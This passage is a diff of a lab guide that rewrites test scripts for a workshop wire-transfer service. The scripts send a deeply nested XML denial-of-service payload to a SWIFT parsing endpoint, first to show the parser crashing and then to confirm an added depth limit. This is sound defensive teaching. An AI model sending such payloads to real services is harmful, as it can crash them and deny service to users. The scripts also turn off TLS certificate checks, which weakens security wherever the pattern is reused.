@@ -291,30 +291,30 @@ Run this in the *Terminal* tab:
 
 [source,bash,role=execute,subs=attributes+]
 ----
-URL="https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse"
-echo "1. Normal request (depth 30) → $URL"
-result=$(curl -sk -w "\n%{http_code}" -X POST "$URL" \
-  -H "Content-Type: text/xml" \
-  -d "$(python3 -c "print('<msg>'*30 + '<data>SWIFT-SETTLEMENT</data>' + '</msg>'*30)")" 2>/dev/null)
-body=$(echo "$result" | head -1)
-code=$(echo "$result" | tail -1)
-if [ "$code" = "200" ]; then
-  echo -e "  \033[32mHTTP $code\033[0m — parsed successfully (${#body} bytes)"
-else
-  echo -e "  \033[31mHTTP $code\033[0m — $body"
-fi
-echo ""
-echo "2. Attack request (depth 10000) → $URL"
-python3 -c "open('/tmp/dos-payload.xml','w').write('<a>'*10000 + 'x' + '</a>'*10000)"
-result=$(curl -sk -w "\n%{http_code}" --max-time 15 -X POST "$URL" \
-  -H "Content-Type: text/xml" --data-binary @/tmp/dos-payload.xml 2>/dev/null)
-body=$(echo "$result" | head -1)
-code=$(echo "$result" | tail -1)
-if [ -z "$body" ]; then
-  echo -e "  \033[31mHTTP $code\033[0m — empty response (StackOverflowError — the parser thread crashed silently)"
-else
-  echo -e "  \033[31mHTTP $code\033[0m — $body"
-fi
+python3 -c "
+import urllib.request, ssl
+URL = 'https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse'
+ctx = ssl._create_unverified_context()
+def test(label, payload):
+    print(f'{label} → {URL}')
+    try:
+        req = urllib.request.Request(URL, data=payload.encode(), headers={'Content-Type': 'text/xml'})
+        resp = urllib.request.urlopen(req, context=ctx, timeout=15)
+        body = resp.read().decode()[:80]
+        print(f'  \033[32mHTTP {resp.status}\033[0m — parsed successfully ({len(body)} bytes)')
+    except urllib.error.HTTPError as e:
+        body = e.read().decode()[:80]
+        if body:
+            print(f'  \033[31mHTTP {e.code}\033[0m — {body}')
+        else:
+            print(f'  \033[31mHTTP {e.code}\033[0m — empty response (StackOverflowError — the parser thread crashed silently)')
+    except Exception as e:
+        print(f'  \033[31mERROR\033[0m — {e}')
+test('1. Normal request (depth 30)', '<msg>'*30 + '<data>SWIFT-SETTLEMENT</data>' + '</msg>'*30)
+print()
+open('/tmp/dos-payload.xml','w').write('<a>'*10000 + 'x' + '</a>'*10000)
+test('2. Attack request (depth 10000)', open('/tmp/dos-payload.xml').read())
+"
 ----
 
 The normal request returns green `HTTP 200` — the app parses it fine. The attack request returns red `HTTP 500` with an *empty response body*. That empty body is the signature of a `StackOverflowError`: the deeply nested XML caused the parser to recurse until the thread's stack was exhausted, and the thread died before it could write a response.
@@ -637,32 +637,32 @@ If you ran the CVE demonstration before the remediation, run the same test again
 
 [source,bash,role=execute,subs=attributes+]
 ----
-URL="https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse"
-echo "1. Normal request (depth 30) → $URL"
-result=$(curl -sk -w "\n%{http_code}" -X POST "$URL" \
-  -H "Content-Type: text/xml" \
-  -d "$(python3 -c "print('<msg>'*30 + '<data>SWIFT-SETTLEMENT</data>' + '</msg>'*30)")" 2>/dev/null)
-body=$(echo "$result" | head -1)
-code=$(echo "$result" | tail -1)
-if [ "$code" = "200" ]; then
-  echo -e "  \033[32mHTTP $code\033[0m — parsed successfully (${#body} bytes)"
-else
-  echo -e "  \033[31mHTTP $code\033[0m — $body"
-fi
-echo ""
-echo "2. Attack request (depth 10000) → $URL"
-python3 -c "open('/tmp/dos-payload.xml','w').write('<a>'*10000 + 'x' + '</a>'*10000)"
-result=$(curl -sk -w "\n%{http_code}" --max-time 15 -X POST "$URL" \
-  -H "Content-Type: text/xml" --data-binary @/tmp/dos-payload.xml 2>/dev/null)
-body=$(echo "$result" | head -1)
-code=$(echo "$result" | tail -1)
-if [ "$code" = "400" ]; then
-  echo -e "  \033[32mHTTP $code\033[0m — $body"
-elif [ -z "$body" ]; then
-  echo -e "  \033[31mHTTP $code\033[0m — empty response (still vulnerable)"
-else
-  echo -e "  \033[31mHTTP $code\033[0m — $body"
-fi
+python3 -c "
+import urllib.request, ssl
+URL = 'https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse'
+ctx = ssl._create_unverified_context()
+def test(label, payload):
+    print(f'{label} → {URL}')
+    try:
+        req = urllib.request.Request(URL, data=payload.encode(), headers={'Content-Type': 'text/xml'})
+        resp = urllib.request.urlopen(req, context=ctx, timeout=15)
+        body = resp.read().decode()[:80]
+        print(f'  \033[32mHTTP {resp.status}\033[0m — parsed successfully ({len(body)} bytes)')
+    except urllib.error.HTTPError as e:
+        body = e.read().decode()[:120]
+        if e.code == 400:
+            print(f'  \033[32mHTTP {e.code}\033[0m — {body}')
+        elif body:
+            print(f'  \033[31mHTTP {e.code}\033[0m — {body}')
+        else:
+            print(f'  \033[31mHTTP {e.code}\033[0m — empty response (still vulnerable)')
+    except Exception as e:
+        print(f'  \033[31mERROR\033[0m — {e}')
+test('1. Normal request (depth 30)', '<msg>'*30 + '<data>SWIFT-SETTLEMENT</data>' + '</msg>'*30)
+print()
+open('/tmp/dos-payload.xml','w').write('<a>'*10000 + 'x' + '</a>'*10000)
+test('2. Attack request (depth 10000)', open('/tmp/dos-payload.xml').read())
+"
 ----
 
 Both requests now return controlled responses. The normal request returns green `HTTP 200` as before. The attack request returns green `HTTP 400` with a clear error message: `"swift xml nesting exceeds application limit of 256"`. The agent added an application-owned depth limit of 256 (below the library's 512 hard-stop) with pre-flight validation — the deeply nested XML is rejected before it ever reaches the parser.
